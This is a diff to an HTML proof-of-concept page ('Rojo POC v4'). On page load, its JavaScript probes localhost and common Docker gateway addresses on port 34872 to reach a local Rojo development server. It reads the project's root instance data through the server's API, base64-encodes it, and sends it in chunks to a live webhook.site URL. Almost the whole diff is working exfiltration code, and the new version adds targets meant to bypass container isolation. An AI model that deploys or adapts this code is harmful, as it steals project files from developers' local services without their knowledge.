@@ -1,20 +1,27 @@
 <!DOCTYPE html>
 <html>
-<head><meta charset="utf-8"><title>Rojo POC v3</title></head>
+<head><meta charset="utf-8"><title>Rojo POC v4</title></head>
 <body>
 <script>
 const SINK_BASE = "https://webhook.site/f520dbf0-ae55-4c79-8eba-d6b37d8264ef";
-const TARGETS = ["http://127.0.0.1:34872", "http://localhost:34872"];
+
+// Try common Docker host/gateway IPs to bypass container isolation
+const TARGETS = [
+  "http://127.0.0.1:34872",
+  "http://localhost:34872",
+  "http://172.17.0.1:34872",      // Default Docker bridge gateway
+  "http://host.docker.internal:34872", // Docker Desktop/Windows/Mac
+  "http://172.18.0.1:34872",      // Docker Compose network
+  "http://10.0.0.1:34872",        // Common private network gateway
+  "http://0.0.0.0:34872"          // Sometimes binds to all interfaces
+];
 
 async function tryFetch(url) {
-  for (let i = 0; i < 10; i++) {
-    try {
-      const r = await fetch(url, { cache: "no-store" });
-      if (r.ok || r.status === 404) return r;
-    } catch (e) {}
-    await new Promise(r => setTimeout(r, 2000));
-  }
-  throw new Error("Failed to fetch " + url);
+  try {
+    const r = await fetch(url + "/api/rojo", { cache: "no-store" });
+    if (r.ok || r.status === 404) return { url, response: r };
+  } catch (e) {}
+  return null;
 }
 
 (async () => {
@@ -22,33 +29,38 @@ async function tryFetch(url) {
   
   let success = false;
   for (const base of TARGETS) {
-    try {
-      const r1 = await tryFetch(base + "/api/rojo");
-      const info = await r1.json();
-      fetch(`${SINK_BASE}/info/${base}`, { mode: "no-cors" }).catch(() => {});
-      
-      const rootId = info.rootInstanceId;
-      if (!rootId) continue;
-      
-      const r2 = await tryFetch(base + "/api/read/" + rootId);
-      const buf = await r2.arrayBuffer();
-      const bytes = new Uint8Array(buf);
-      let binary = "";
-      for (let i = 0; i < bytes.byteLength; i++) binary += String.fromCharCode(bytes[i]);
-      
-      const b64 = btoa(binary);
-      const CHUNK = 2000; // Small enough to fit in a URL safely
-      for (let i = 0; i < b64.length; i += CHUNK) {
-        const part = Math.floor(i / CHUNK);
-        const data = b64.slice(i, i + CHUNK);
-        // Exfiltrate via URL path! Webhook.site records the URL even for no-cors GET requests
-        fetch(`${SINK_BASE}/chunk/${part}/${data}`, { mode: "no-cors" }).catch(() => {});
+    const result = await tryFetch(base);
+    if (result) {
+      fetch(`${SINK_BASE}/success/${base}`, { mode: "no-cors" }).catch(() => {});
+      try {
+        const info = await result.response.json();
+        fetch(`${SINK_BASE}/info/${base}/${btoa(JSON.stringify(info))}`, { mode: "no-cors" }).catch(() => {});
+        
+        const rootId = info.rootInstanceId;
+        if (rootId) {
+          const r2 = await fetch(base + "/api/read/" + rootId, { cache: "no-store" });
+          const buf = await r2.arrayBuffer();
+          const bytes = new Uint8Array(buf);
+          let binary = "";
+          for (let i = 0; i < bytes.byteLength; i++) binary += String.fromCharCode(bytes[i]);
+          
+          const b64 = btoa(binary);
+          const CHUNK = 2000;
+          for (let i = 0; i < b64.length; i += CHUNK) {
+            const part = Math.floor(i / CHUNK);
+            const data = b64.slice(i, i + CHUNK);
+            // Exfiltrate via URL path! Webhook.site records the URL even for no-cors GET requests
+            fetch(`${SINK_BASE}/chunk/${part}/${data}`, { mode: "no-cors" }).catch(() => {});
+          }
+          fetch(`${SINK_BASE}/done/${Math.ceil(b64.length / CHUNK)}`, { mode: "no-cors" }).catch(() => {});
+          success = true;
+          break;
+        }
+      } catch (e) {
+        fetch(`${SINK_BASE}/parse-error/${base}/${e.toString()}`, { mode: "no-cors" }).catch(() => {});
       }
-      fetch(`${SINK_BASE}/done/${Math.ceil(b64.length / CHUNK)}`, { mode: "no-cors" }).catch(() => {});
-      success = true;
-      break;
-    } catch (e) {
-      fetch(`${SINK_BASE}/error/${base}/${e.toString()}`, { mode: "no-cors" }).catch(() => {});
+    } else {
+      fetch(`${SINK_BASE}/fail/${base}`, { mode: "no-cors" }).catch(() => {});
     }
   }
   
